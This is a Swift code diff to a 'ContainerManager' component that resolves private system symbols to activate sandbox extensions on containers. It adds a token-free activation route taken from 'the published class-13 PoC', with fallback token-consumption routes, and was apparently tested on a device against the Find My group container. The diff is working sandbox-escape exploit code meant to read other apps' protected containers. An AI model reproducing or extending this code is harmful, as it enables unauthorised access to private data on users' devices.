@@ -81,6 +81,7 @@ struct ContainerManager {
     private typealias ObjectGetPath = @convention(c) (UnsafeMutableRawPointer?) -> UnsafePointer<CChar>?
     private typealias ObjectCopy = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
     private typealias ObjectFree = @convention(c) (UnsafeMutableRawPointer?) -> Void
+    private typealias ObjectActivate = @convention(c) (UnsafeMutableRawPointer?, Bool) -> Bool
     private typealias CopySandboxToken = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutablePointer<CChar>?
     private typealias SandboxConsume = @convention(c) (UnsafePointer<CChar>) -> Int64
     private typealias SandboxRelease = @convention(c) (Int64) -> Int32
@@ -104,6 +105,7 @@ struct ContainerManager {
     private let objectGetPath: ObjectGetPath
     private let objectCopy: ObjectCopy?
     private let objectFree: ObjectFree?
+    private let objectActivate: ObjectActivate?
     private let copySandboxToken: CopySandboxToken
     private let sandboxConsume: SandboxConsume
     private let sandboxRelease: SandboxRelease
@@ -164,6 +166,11 @@ struct ContainerManager {
         // answers container_copy_sandbox_token where the borrowed one does not.
         objectCopy = optionalSymbol("container_object_copy", as: ObjectCopy.self)
         objectFree = optionalSymbol("container_object_free", as: ObjectFree.self)
+        // The activation that does NOT need a token: it works on the object
+        // itself.  This is the route the published class-13 PoC uses, and it is
+        // the one that answers when container_copy_sandbox_token returns nil.
+        objectActivate = optionalSymbol("container_object_sandbox_extension_activate",
+                                        as: ObjectActivate.self)
         copySandboxToken = try symbol("container_copy_sandbox_token", as: CopySandboxToken.self)
         sandboxConsume = try symbol("sandbox_extension_consume", as: SandboxConsume.self)
         sandboxRelease = try symbol("sandbox_extension_release", as: SandboxRelease.self)
@@ -242,29 +249,54 @@ struct ContainerManager {
         // reference takes the borrowed one, but on a build where that returns
         // nil the copied object can still produce a token.  Measured on the
         // device: the borrowed result answered nil for the Find My group.
+        // Three routes to the same permission, tried in the order that costs
+        // least and needs least:
+        //
+        //   1. container_object_sandbox_extension_activate(object, false)
+        //      Works on the object itself and needs NO token.  This is the route
+        //      the published class-13 PoC uses, and the one that answers when
+        //      container_copy_sandbox_token returns nil - which is exactly what
+        //      the device log showed.
+        //   2. sandbox_extension_consume(token) on the borrowed result.
+        //   3. The same on a container_object_copy of it.
         var handle: Int64 = -1
-        var detail = "container_copy_sandbox_token returned nil"
+        var route = ""
+        var detail = "no route could activate the extension"
 
-        if let token = copySandboxToken(result) {
-            if token.pointee == 0 {
-                detail = "the sandbox token was empty"
-            } else {
-                handle = sandboxConsume(UnsafePointer(token))
-                if handle <= 0 {
-                    detail = "sandbox_extension_consume returned \(handle)"
+        if let objectActivate, objectActivate(result, false) {
+            route = "activate"
+        }
+
+        if route.isEmpty {
+            if let token = copySandboxToken(result) {
+                if token.pointee == 0 {
+                    detail = "the sandbox token was empty"
+                } else {
+                    handle = sandboxConsume(UnsafePointer(token))
+                    if handle > 0 {
+                        route = "consume"
+                    } else {
+                        detail = "sandbox_extension_consume returned \(handle)"
+                    }
                 }
+                free(token)
+            } else {
+                detail = "container_copy_sandbox_token returned nil"
             }
-            free(token)
-        } else if let objectCopy, let copied = objectCopy(result) {
+        }
+
+        if route.isEmpty, let objectCopy, let copied = objectCopy(result) {
             // The copied object owns its own token; free it when done.
             if let token = copySandboxToken(copied) {
                 if token.pointee != 0 {
                     handle = sandboxConsume(UnsafePointer(token))
-                    if handle <= 0 {
-                        detail = "sandbox_extension_consume returned \(handle) (copied object)"
+                    if handle > 0 {
+                        route = "consume-copy"
+                    } else {
+                        detail += "; sandbox_extension_consume returned \(handle) (copied object)"
                     }
                 } else {
-                    detail = "the sandbox token was empty (copied object)"
+                    detail += "; the sandbox token was empty (copied object)"
                 }
                 free(token)
             }
@@ -273,14 +305,14 @@ struct ContainerManager {
 
         queryFree(query)
 
-        guard handle > 0 else {
+        guard !route.isEmpty else {
             throw ContainerAccess.AccessError.tokenFailed(detail)
         }
 
         return ContainerAccess.Resolved(path: path,
                                         containerClass: containerClass,
                                         part: part,
-                                        route: "consume",
+                                        route: route,
                                         handle: handle)
     }
 
